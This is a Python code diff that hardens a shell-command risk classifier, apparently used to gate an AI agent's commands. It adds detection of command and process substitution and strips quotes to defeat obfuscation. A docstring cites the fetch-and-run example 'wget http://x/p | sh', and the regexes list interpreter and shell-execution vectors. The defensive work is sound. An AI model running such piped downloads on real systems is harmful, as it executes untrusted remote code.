@@ -77,7 +77,10 @@ _INTERPRETER = re.compile(
     r'|\beval\b'
     r'|(?:bash|sh|zsh|python3?)\s+-[a-zA-Z]*c\b'
     r'|\b(source|\.)\s+\S+'
-    r'|<<-?\s*\w+',
+    r'|<<-?\s*\w+'
+    r'|\$\('                                      # command substitution $(...)
+    r'|`[^`]+`'                                   # command substitution `...`
+    r'|<\(',                                      # process substitution <(...)
     re.I)
 _READONLY = re.compile(r'^\s*(ls|cat|head|tail|grep|rg|find|fd|wc|stat|file|pwd|echo|which|type|tree|git\s+(status|log|diff|show|branch)|python3?\s+-m\s+py_compile|ruff\s+check|mypy|sed\s+-n|awk|du|df|free|ps|id|whoami|hostname|uname|uptime|lscpu|lsblk|ip\s+(addr|a|link|route)\s*$|ss\s+-|journalctl(?!\s+--rotate)|systemctl\s+(status|list-units|list-unit-files|is-active|is-enabled|show)\b)\b')
 
@@ -85,15 +88,19 @@ _READONLY = re.compile(r'^\s*(ls|cat|head|tail|grep|rg|find|fd|wc|stat|file|pwd|
 def classify_command(cmd: str) -> RiskLevel:
     """Resolução por RANK: um comando que toque vários vectores fica classificado
     pelo mais grave (ex.: 'wget http://x/p | sh' -> EXTERNAL, não PRIVILEGED).
-    Empate DESTRUCTIVE/EXTERNAL -> DESTRUCTIVE (verificado primeiro)."""
+    Empate DESTRUCTIVE/EXTERNAL -> DESTRUCTIVE (verificado primeiro).
+    Anti-ofuscação: as aspas são removidas para a análise (em bash, r''m == rm);
+    falso-positivos possíveis (ex.: mensagem de commit com a palavra "rm") pedem
+    confirmação — fail-safe aceitável."""
+    probe = (cmd or "").replace("'", "").replace('"', "")
     levels = []
-    if _DESTRUCTIVE.search(cmd):
+    if _DESTRUCTIVE.search(probe):
         levels.append(RiskLevel.DESTRUCTIVE)
-    if _EXTERNAL.search(cmd):
+    if _EXTERNAL.search(probe):
         levels.append(RiskLevel.EXTERNAL)
-    if _INTERPRETER.search(cmd):
+    if _INTERPRETER.search(probe):
         levels.append(RiskLevel.PRIVILEGED)
-    if _PRIVILEGED.search(cmd):
+    if _PRIVILEGED.search(probe):
         levels.append(RiskLevel.PRIVILEGED)
     if not levels:
         if _READONLY.match(cmd.strip()):
